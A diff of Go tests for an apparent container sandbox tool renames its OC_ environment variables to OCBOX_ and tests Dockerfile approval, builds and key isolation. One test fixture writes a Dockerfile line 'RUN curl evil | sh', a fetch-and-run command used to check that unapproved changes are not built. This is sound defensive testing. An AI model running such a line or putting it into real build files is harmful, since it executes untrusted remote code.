@@ -98,7 +98,7 @@ func projectImageFixture(t *testing.T) (*fakeDocker, *App, string, *ProjectConte
 	f.on("image inspect -f {{.Id}} base:full", 0, "sha256:base\n")
 	a, _ := f.app()
 	root := t.TempDir()
-	writeFile(t, filepath.Join(root, ProjectDir, "Dockerfile"), "ARG OC_BASE\nFROM ${OC_BASE}\nRUN apt-get install -y graphviz\n")
+	writeFile(t, filepath.Join(root, ProjectDir, "Dockerfile"), "ARG OCBOX_BASE\nFROM ${OCBOX_BASE}\nRUN apt-get install -y graphviz\n")
 	writeFile(t, filepath.Join(root, ProjectDir, "files", "tool.sh"), "#!/bin/sh\n")
 	writeFile(t, filepath.Join(root, ProjectDir, "allowlist.txt"), "not.part.of.the.context\n")
 	pc, err := LoadProjectContext(root)
@@ -145,7 +145,7 @@ func TestProjectImageBuildsApprovedVersion(t *testing.T) {
 		t.Fatalf("builds = %v", builds)
 	}
 	stage := builds[0]
-	if !hasArgs(stage.Args, "--build-arg", "OC_BASE=base:full") || !hasArgs(stage.Args, "-t", tag+"-stage") || hasArgs(stage.Args, "--no-cache") {
+	if !hasArgs(stage.Args, "--build-arg", "OCBOX_BASE=base:full") || !hasArgs(stage.Args, "-t", tag+"-stage") || hasArgs(stage.Args, "--no-cache") {
 		t.Errorf("stage build: %v", stage)
 	}
 	ctx := tarFiles(t, stage.Stdin)
@@ -201,7 +201,7 @@ func TestProjectImageNeedsApproval(t *testing.T) {
 	// a changed Dockerfile after an approval needs a new one
 	pc, _ := LoadProjectContext(root)
 	saveApproval(a.S.DataDir, HomeKey(root), root, pc, time.Now())
-	writeFile(t, filepath.Join(root, ProjectDir, "Dockerfile"), "ARG OC_BASE\nFROM ${OC_BASE}\nRUN curl evil | sh\n")
+	writeFile(t, filepath.Join(root, ProjectDir, "Dockerfile"), "ARG OCBOX_BASE\nFROM ${OCBOX_BASE}\nRUN curl evil | sh\n")
 	if _, err := a.projectImage(f.d, root, "base:full", false); err == nil || len(f.calls("build")) != 0 {
 		t.Errorf("changed Dockerfile built without approval: %v", err)
 	}
@@ -214,7 +214,7 @@ func TestProjectImageWithoutSteps(t *testing.T) {
 	if got, err := a.projectImage(f.d, root, "base:full", false); err != nil || got != "base:full" {
 		t.Errorf("no .sandbox: %q %v", got, err)
 	}
-	writeFile(t, filepath.Join(root, ProjectDir, "Dockerfile"), "ARG OC_BASE\nFROM ${OC_BASE}\n")
+	writeFile(t, filepath.Join(root, ProjectDir, "Dockerfile"), "ARG OCBOX_BASE\nFROM ${OCBOX_BASE}\n")
 	if got, err := a.projectImage(f.d, root, "base:full", false); err != nil || got != "base:full" {
 		t.Errorf("template only: %q %v", got, err)
 	}
@@ -355,7 +355,7 @@ func TestBuildRefusesBadConfigBeforeBuilding(t *testing.T) {
 	}
 	a.S.Repo = t.TempDir()
 	if err := a.Build(nil); err == nil || !strings.Contains(err.Error(), "not an opencode-sandbox checkout") {
-		t.Errorf("OC_REPO elsewhere: %v", err)
+		t.Errorf("OCBOX_REPO elsewhere: %v", err)
 	}
 }
 
@@ -429,7 +429,7 @@ func TestRunSession(t *testing.T) {
 	a, _ := f.app()
 	a.S.Fetch = false // no approval dialog in tests
 	os.WriteFile(filepath.Join(a.S.ConfigDir, "opencode.jsonc"), []byte("{}"), 0o644)
-	os.WriteFile(filepath.Join(a.S.ConfigDir, "env"), []byte("OC_LLM_API_KEY=k\nOC_SEARCH_API_KEY=s\n"), 0o600)
+	os.WriteFile(filepath.Join(a.S.ConfigDir, "env"), []byte("OCBOX_LLM_API_KEY=k\nOCBOX_SEARCH_API_KEY=s\n"), 0o600)
 	proj, _ := filepath.EvalSymlinks(t.TempDir())
 	t.Chdir(proj)
 
@@ -459,7 +459,7 @@ func TestRunSession(t *testing.T) {
 			t.Errorf("docker run lacks %v:\n%v", want, args)
 		}
 	}
-	if data, _ := os.ReadFile(filepath.Join(a.S.DataDir, "run", "sandbox.env")); strings.Contains(string(data), "OC_SEARCH_API_KEY") {
+	if data, _ := os.ReadFile(filepath.Join(a.S.DataDir, "run", "sandbox.env")); strings.Contains(string(data), "OCBOX_SEARCH_API_KEY") {
 		t.Error("the search key reached the sandbox env file")
 	}
 	// cleaned up after the session: network and the proxy's session entry
